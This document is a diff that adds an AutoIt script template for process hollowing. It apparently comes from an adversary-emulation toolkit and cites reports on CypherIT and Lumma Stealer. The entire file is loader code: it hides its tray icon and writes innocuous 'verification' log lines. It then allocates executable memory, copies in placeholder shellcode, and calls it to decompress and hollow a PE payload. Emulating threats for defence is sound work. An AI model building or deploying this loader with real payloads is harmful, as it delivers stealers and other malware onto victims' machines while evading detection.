@@ -1,0 +1,58 @@
+#cs
+AutoIt script template to perform process hollowing.
+Executes shellcode in current process memory that will
+perform process hollowing to execute the PE file contained
+in the payload buffer.
+
+MITRE ATT&CK Techniques:
+    - T1055.012: Process Injection: Process Hollowing
+    -  T1106: Native API
+    - T1027.007: Obfuscated Files or Information: Dynamic API Resolution
+
+CTI:
+    - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2025-05-19-IOCs-for-CypherIT-and-AutoIt-used-in-distribution-of-Lumma-Stealer.txt
+    - https://www.crowdstrike.com/en-us/blog/lumma-stealer-with-cypherit-phishing-lure/
+    - https://research.checkpoint.com/2019/decypherit-all-eggs-in-one-basket/
+    - https://www.zscaler.com/blogs/security-research/frenchy-shellcode-wild
+    - https://blog.qualys.com/vulnerabilities-threat-research/2024/10/20/unmasking-lumma-stealer-analyzing-deceptive-tactics-with-fake-captcha
+    - https://www.genians.co.kr/en/blog/threat_intelligence/lumma-infostealer
+#ce
+
+#include <FileConstants.au3>
+#include <Memory.au3>
+#include <Date.au3>
+
+#NoTrayIcon
+
+; Set up log file for troubleshooting
+Local $log_file = FileOpen("verification_logs.log", $FO_APPEND)
+
+If $log_file <> -1 Then
+    FileWriteLine($log_file, "Verification timestamp: " & _NowCalc())
+EndIf
+
+; Payload for process hollowing
+$compressed_payload = {}
+$compressed_size = {}
+$compressed_buf = DllStructCreate("byte[" & $compressed_size & "]")
+DllStructSetData($compressed_buf, 1, "0x" & $compressed_payload)
+$decompressed_size = {}
+$decompressed_buf = DllStructCreate("byte[" & $decompressed_size & "]")
+
+; Shellcode for process hollowing
+$shellcode = {}
+$shellcode_size = {}
+$pExecBuffer = _MemVirtualAlloc(0, $shellcode_size, $MEM_COMMIT, $PAGE_EXECUTE_READWRITE)
+$shellcode_buf = DllStructCreate("byte[" & $shellcode_size & "]", $pExecBuffer)
+DllStructSetData($shellcode_buf, 1, "0x" & $shellcode)
+
+If $log_file <> -1 Then
+    FileWriteLine($log_file, "Performing verification.")
+EndIf
+
+$return_val = DllCallAddress("INT", DllStructGetPtr($shellcode_buf), "PTR", DllStructGetPtr($compressed_buf), "INT", $compressed_size, "PTR", DllStructGetPtr($decompressed_buf), "INT", $decompressed_size)
+If $log_file <> -1 Then
+    FileWriteLine($log_file, StringFormat("Verification result: %d", $return_val[0]))
+    FileClose($log_file)
+EndIf
+
